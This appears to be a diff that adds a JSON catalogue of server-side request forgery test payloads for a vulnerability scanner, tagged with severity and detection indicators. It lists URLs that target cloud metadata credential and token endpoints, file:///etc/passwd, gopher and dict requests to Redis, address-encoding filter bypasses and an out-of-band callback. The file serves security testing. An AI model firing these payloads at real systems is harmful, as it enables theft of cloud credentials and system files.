@@ -1,0 +1,540 @@
+{
+  "category": "ssrf",
+  "entries": [
+    {
+      "category": "ssrf",
+      "confidence": "firm",
+      "cwe": 918,
+      "id": "ssrf-aws-imdsv2-token",
+      "indicators": [
+        "a bare token string (X-aws-ec2-metadata-token)"
+      ],
+      "kind": "url",
+      "mode": "aggressive",
+      "owasp": "A10:2021",
+      "payload": "http://169.254.169.254/latest/api/token",
+      "provenance": [
+        {
+          "ref": "AWS docs - IMDSv2 PUT /latest/api/token then GET with X-aws-ec2-metadata-token",
+          "source": "curated"
+        }
+      ],
+      "severity": "critical",
+      "tags": [
+        "aws",
+        "imdsv2",
+        "ssrf"
+      ],
+      "technique": "aws-imdsv2-token"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-cloud-metadata",
+      "indicators": [
+        "ami-id"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://169.254.169.254/latest/meta-data/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "METADATA_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "cloud-metadata"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-cloud-metadata-2",
+      "indicators": [
+        "AccessKeyId"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "METADATA_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "cloud-metadata"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-cloud-metadata-3",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://169.254.169.254/latest/user-data",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "METADATA_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "cloud-metadata"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-cloud-metadata-4",
+      "indicators": [
+        "attributes"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://metadata.google.internal/computeMetadata/v1/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "METADATA_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "cloud-metadata"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-cloud-metadata-5",
+      "indicators": [
+        "access_token"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "METADATA_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "cloud-metadata"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-cloud-metadata-6",
+      "indicators": [
+        "compute"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://169.254.169.254/metadata/instance?api-version=2021-02-01",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "METADATA_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "cloud-metadata"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-cloud-metadata-7",
+      "indicators": [
+        "access_token"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://169.254.169.254/metadata/identity/oauth2/token?api-version=2018-02-01&resource=https://management.azure.com/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "METADATA_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "cloud-metadata"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-dict-scheme",
+      "indicators": [
+        "redis_version"
+      ],
+      "kind": "url",
+      "mode": "aggressive",
+      "owasp": "A10:2021",
+      "payload": "dict://127.0.0.1:6379/INFO",
+      "provenance": [
+        {
+          "ref": "HackTricks SSRF - dict://",
+          "source": "curated"
+        }
+      ],
+      "severity": "medium",
+      "tags": [
+        "dict",
+        "protocol-handler",
+        "ssrf"
+      ],
+      "technique": "dict-scheme"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "firm",
+      "cwe": 918,
+      "id": "ssrf-file-scheme",
+      "indicators": [
+        "root:*:",
+        "root:x:"
+      ],
+      "kind": "url",
+      "mode": "aggressive",
+      "owasp": "A10:2021",
+      "payload": "file:///etc/passwd",
+      "provenance": [
+        {
+          "ref": "skill performing-ssrf-vulnerability-exploitation - protocol handlers",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "lfi",
+        "protocol-handler",
+        "ssrf"
+      ],
+      "technique": "file-scheme"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-gopher-redis",
+      "indicators": [
+        "redis_version",
+        "used_memory"
+      ],
+      "kind": "url",
+      "mode": "aggressive",
+      "owasp": "A10:2021",
+      "payload": "gopher://127.0.0.1:6379/_INFO",
+      "provenance": [
+        {
+          "ref": "HackTricks SSRF - gopher:// to Redis",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "gopher",
+        "protocol-handler",
+        "redis",
+        "ssrf"
+      ],
+      "technique": "gopher-redis"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ip-encoding-bypass",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://2852039166/latest/meta-data/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "BYPASS_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "ip-encoding-bypass"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ip-encoding-bypass-2",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://0xa9fea9fe/latest/meta-data/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "BYPASS_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "ip-encoding-bypass"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ip-encoding-bypass-3",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://0251.0376.0251.0376/latest/meta-data/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "BYPASS_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "ip-encoding-bypass"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ip-encoding-bypass-4",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://[::ffff:169.254.169.254]/latest/meta-data/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "BYPASS_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "ip-encoding-bypass"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ip-encoding-bypass-5",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://0/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "BYPASS_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "ip-encoding-bypass"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ip-encoding-bypass-6",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://{{OOB_DOMAIN}}/redirect?url=http://169.254.169.254/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "BYPASS_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "ip-encoding-bypass"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ip-encoding-bypass-7",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://a]@169.254.169.254/latest/meta-data/",
+      "provenance": [
+        {
+          "file": "scripts/agent.py",
+          "license": "Apache-2.0",
+          "name": "performing-ssrf-vulnerability-exploitation",
+          "skill_version": "1.0",
+          "source": "skill",
+          "symbol": "BYPASS_PAYLOADS"
+        }
+      ],
+      "severity": "critical",
+      "tags": [],
+      "technique": "ip-encoding-bypass"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-ipv6-loopback",
+      "indicators": [],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://[::1]/",
+      "provenance": [
+        {
+          "ref": "HackTricks SSRF - IPv6 loopback",
+          "source": "curated"
+        }
+      ],
+      "severity": "medium",
+      "tags": [
+        "internal",
+        "ipv6",
+        "ssrf"
+      ],
+      "technique": "ipv6-loopback"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "tentative",
+      "cwe": 918,
+      "id": "ssrf-loopback",
+      "indicators": [
+        "latency delta",
+        "response differs from external baseline"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://127.0.0.1:80/",
+      "provenance": [
+        {
+          "ref": "PortSwigger - Basic SSRF against the local server",
+          "source": "curated"
+        }
+      ],
+      "severity": "medium",
+      "tags": [
+        "internal",
+        "ssrf"
+      ],
+      "technique": "loopback"
+    },
+    {
+      "category": "ssrf",
+      "confidence": "firm",
+      "cwe": 918,
+      "id": "ssrf-oob-callback",
+      "indicators": [
+        "OOB HTTP/DNS interaction with matching token"
+      ],
+      "kind": "url",
+      "mode": "probe",
+      "owasp": "A10:2021",
+      "payload": "http://{{OOB_DOMAIN}}/{{OOB_TOKEN}}",
+      "provenance": [
+        {
+          "ref": "PortSwigger - Blind SSRF with out-of-band detection",
+          "source": "curated"
+        }
+      ],
+      "severity": "high",
+      "tags": [
+        "oob",
+        "ssrf"
+      ],
+      "technique": "oob-callback"
+    }
+  ],
+  "generators": [
+    "extract_skills@54a79883",
+    "extract_vault@621072a"
+  ],
+  "schema_version": 1
+}
